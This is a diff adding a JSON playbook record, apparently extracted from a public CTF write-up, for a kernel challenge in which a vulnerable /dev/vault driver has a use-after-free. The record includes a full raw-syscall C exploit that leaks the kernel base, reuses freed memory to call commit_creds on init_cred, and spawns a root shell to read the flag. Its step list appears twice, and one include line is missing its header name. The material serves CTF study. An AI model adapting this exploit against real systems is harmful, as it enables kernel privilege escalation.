@@ -1,0 +1,160 @@
+{
+  "id": "legeek117-battlectf2026-writeups-67270def37c9",
+  "technique_id": "TECH-E403D9A10C2FBFF2",
+  "name": "PWN#007 — Kernel Vault UAF Privilege Escalation",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "QEMU VM (qemu-system-x86_64, SMEP on, SMAP off, 256M RAM) boots a minimal busybox initramfs. The init script writes the flag to /root/flag.txt (mode 0400, owner root), scrubs itself, then drops to an unprivileged user shell. A built-in kernel driver vault registers /dev/vault as a misc device.",
+  "concept": "The FREE ioctl frees both header->data_buf and header but leaves vault_lock[slot] pointing at the freed header — a classic dangling pointer / UAF. The slot can then be re-used via NOTIFY or READ against freed-and-reused memory.",
+  "objective": "Reproduce the documented solution for PWN#007 — Kernel Vault UAF Privilege Escalation and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Driver reverse engineering",
+    "Full exploit"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [
+    "The vault driver's FREE handler frees the header and data buffer",
+    "Because the header (0x20 bytes) and a size-0x20 data buffer come from",
+    "The NOTIFY command's indirect call (x86_indirect_thunk_rdx) is",
+    "KASLR is defeated by GET_NOTIFY, which returns the runtime address",
+    "SMEP is on but irrelevant — we call a kernel function with a kernel"
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Legeek117/battlectf2026_writeups",
+    "url": "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/pwn/pwn007-kernel-vault.md",
+    "author": "Legeek117",
+    "license": "not stated",
+    "path": "writeups/pwn/pwn007-kernel-vault.md",
+    "commit": "22ceb19d52c85bcfcd4bdc0c2395ebe352178bad",
+    "retrieved_at": "2026-11-26T18:01:01.800673+00:00",
+    "content_sha256": "277c816e7522a3d970997b4d9f9fec8c0912dd950d466737b93574c4695de823",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "6ac3f027be54706df14a7f115fab122aebbd83176316b14722c7b19b61900f70",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 2,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/pwn/pwn007-kernel-vault.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/pwn/pwn007-kernel-vault.md"
+  ],
+  "source_repository": "Legeek117/battlectf2026_writeups",
+  "author": "Legeek117",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:01:01.800716+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "PWN#007 — Kernel Vault UAF Privilege Escalation",
+      "rop",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "driver-reverse-engineering",
+      "phase": "analysis",
+      "title": "Driver reverse engineering",
+      "action": "Symbols from nm vmlinux: The ioctl handler supports 6 commands. The per-slot header struct (0x20 bytes, kmalloc-32) is: KEY = 0x6f6f56e06f2d7f60 is a true constant (not relocated). The XOR target in ALLOC and the stored value in NOTIFY are both relocated by R_X86_64_32S relocations, so they track the runtime address of vault_default_notify even with KASLR on.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "struct vault_header {\n    uint64_t enc_notify;   // offset 0x00: KEY ^ target_func_addr\n    uint64_t arg;          // offset 0x08: first arg passed to target\n    uint64_t size;         // offset 0x10: data_buf size\n    void    *data_buf;     // offset 0x18: kmalloc'd data buffer\n};",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Full exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "full-exploit",
+      "phase": "exploitation",
+      "title": "Full exploit",
+      "action": "Compile: gcc -static -nostdlib -Os -s -fno-builtin -o pwn007_mini pwn007_mini.c",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// pwn007_mini.c — raw-syscall, no libc, 8.8KB static binary\n#include \n#define STATIC_VAULT_IOCTL  0xffffffff8156efa0ULL\n#define STATIC_COMMIT_CREDS 0xffffffff810a13b0ULL\n#define STATIC_INIT_CRED    0xffffffff82851000ULL\n#define KEY                 0x6f6f56e06f2d7f60ULL\n#define A_ALLOC  0x40085601\n#define A_FREE   0x40045602\n#define A_WRITE  0x40105604\n#define A_NOTIFY 0x40045605\n#define A_GETNOT 0x80085606\n\nstatic long sys_open(const char *p, int f) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(2),\"D\"(p),\"S\"(f):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_ioctl(int fd, unsigned long cmd, void *arg) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(16),\"D\"((long)fd),\"S\"(cmd),\"d\"(arg):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_write(int fd, const void *b, unsigned long n) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(1),\"D\"((long)fd),\"S\"(b),\"d\"(n):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_execve(const char *p, char *const argv[], char *const env[]) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(59),\"D\"(p),\"S\"(argv),\"d\"(env):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_getuid(void) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(102):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic void sys_exit(int code) {\n    __asm__ volatile(\"syscall\"::\"a\"(60),\"D\"((long)code)); __builtin_unreachable();\n}\nstatic void emit(const char *s) {\n    unsigned long n = 0; while (((const volatile char*)s)[n]) n++;\n    sys_write(1, s, n);\n}\n\nvoid _start(void) {\n    int fd = (int)sys_open(\"/dev/vault\", 2);\n    if (fd < 0) { emit(\"open fail\\n\"); sys_exit(1); }\n\n    uint64_t runtime_ioctl = 0;\n    sys_ioctl(fd, A_GETNOT, &runtime_ioctl);\n    uint64_t slide = runtime_ioctl - STATIC_VAULT_IOCTL;\n    uint64_t commit = STATIC_COMMIT_CREDS + slide;\n    uint64_t cred   = STATIC_INIT_CRED  + slide;\n\n    struct { uint32_t slot; uint32_t size; } a = {0, 0x20};\n    sys_ioctl(fd, A_ALLOC, &a);\n    uint32_t slot = 0;\n    sys_ioctl(fd, A_FREE, &slot);\n    a.slot = 1; a.size = 0x20;\n    sys_ioctl(fd, A_ALLOC, &a);\n\n    uint64_t payload[2];\n    payload[0] = KEY ^ commit;\n    payload[1] = cred;\n    struct { uint32_t slot; uint32_t len; uint64_t src; } w = {1, 16, (uint64_t)payload};\n    sys_ioctl(fd, A_WRITE, &w);\n\n    slot = 0;\n    sys_ioctl(fd, A_NOTIFY, &slot);\n\n    if (sys_getuid() == 0) {\n        emit(\"root!\\n\");\n        char *argv[] = {\"/bin/sh\", \"-c\", \"id; cat /root/flag.txt\", 0};\n        char *envp[] = {0};\n        sys_execve(\"/bin/sh\", argv, envp);\n    }\n    sys_exit(1);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "driver-reverse-engineering",
+      "phase": "analysis",
+      "title": "Driver reverse engineering",
+      "action": "Symbols from nm vmlinux: The ioctl handler supports 6 commands. The per-slot header struct (0x20 bytes, kmalloc-32) is: KEY = 0x6f6f56e06f2d7f60 is a true constant (not relocated). The XOR target in ALLOC and the stored value in NOTIFY are both relocated by R_X86_64_32S relocations, so they track the runtime address of vault_default_notify even with KASLR on.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "struct vault_header {\n    uint64_t enc_notify;   // offset 0x00: KEY ^ target_func_addr\n    uint64_t arg;          // offset 0x08: first arg passed to target\n    uint64_t size;         // offset 0x10: data_buf size\n    void    *data_buf;     // offset 0x18: kmalloc'd data buffer\n};",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Full exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "full-exploit",
+      "phase": "exploitation",
+      "title": "Full exploit",
+      "action": "Compile: gcc -static -nostdlib -Os -s -fno-builtin -o pwn007_mini pwn007_mini.c",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// pwn007_mini.c — raw-syscall, no libc, 8.8KB static binary\n#include \n#define STATIC_VAULT_IOCTL  0xffffffff8156efa0ULL\n#define STATIC_COMMIT_CREDS 0xffffffff810a13b0ULL\n#define STATIC_INIT_CRED    0xffffffff82851000ULL\n#define KEY                 0x6f6f56e06f2d7f60ULL\n#define A_ALLOC  0x40085601\n#define A_FREE   0x40045602\n#define A_WRITE  0x40105604\n#define A_NOTIFY 0x40045605\n#define A_GETNOT 0x80085606\n\nstatic long sys_open(const char *p, int f) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(2),\"D\"(p),\"S\"(f):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_ioctl(int fd, unsigned long cmd, void *arg) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(16),\"D\"((long)fd),\"S\"(cmd),\"d\"(arg):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_write(int fd, const void *b, unsigned long n) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(1),\"D\"((long)fd),\"S\"(b),\"d\"(n):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_execve(const char *p, char *const argv[], char *const env[]) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(59),\"D\"(p),\"S\"(argv),\"d\"(env):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic long sys_getuid(void) {\n    long ret; __asm__ volatile(\"syscall\":\"=a\"(ret):\"0\"(102):\"rcx\",\"r11\",\"memory\"); return ret;\n}\nstatic void sys_exit(int code) {\n    __asm__ volatile(\"syscall\"::\"a\"(60),\"D\"((long)code)); __builtin_unreachable();\n}\nstatic void emit(const char *s) {\n    unsigned long n = 0; while (((const volatile char*)s)[n]) n++;\n    sys_write(1, s, n);\n}\n\nvoid _start(void) {\n    int fd = (int)sys_open(\"/dev/vault\", 2);\n    if (fd < 0) { emit(\"open fail\\n\"); sys_exit(1); }\n\n    uint64_t runtime_ioctl = 0;\n    sys_ioctl(fd, A_GETNOT, &runtime_ioctl);\n    uint64_t slide = runtime_ioctl - STATIC_VAULT_IOCTL;\n    uint64_t commit = STATIC_COMMIT_CREDS + slide;\n    uint64_t cred   = STATIC_INIT_CRED  + slide;\n\n    struct { uint32_t slot; uint32_t size; } a = {0, 0x20};\n    sys_ioctl(fd, A_ALLOC, &a);\n    uint32_t slot = 0;\n    sys_ioctl(fd, A_FREE, &slot);\n    a.slot = 1; a.size = 0x20;\n    sys_ioctl(fd, A_ALLOC, &a);\n\n    uint64_t payload[2];\n    payload[0] = KEY ^ commit;\n    payload[1] = cred;\n    struct { uint32_t slot; uint32_t len; uint64_t src; } w = {1, 16, (uint64_t)payload};\n    sys_ioctl(fd, A_WRITE, &w);\n\n    slot = 0;\n    sys_ioctl(fd, A_NOTIFY, &slot);\n\n    if (sys_getuid() == 0) {\n        emit(\"root!\\n\");\n        char *argv[] = {\"/bin/sh\", \"-c\", \"id; cat /root/flag.txt\", 0};\n        char *envp[] = {0};\n        sys_execve(\"/bin/sh\", argv, envp);\n    }\n    sys_exit(1);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:01:02.549890+00:00",
+  "updated_at": "2026-11-26T18:01:02.549913+00:00"
+}
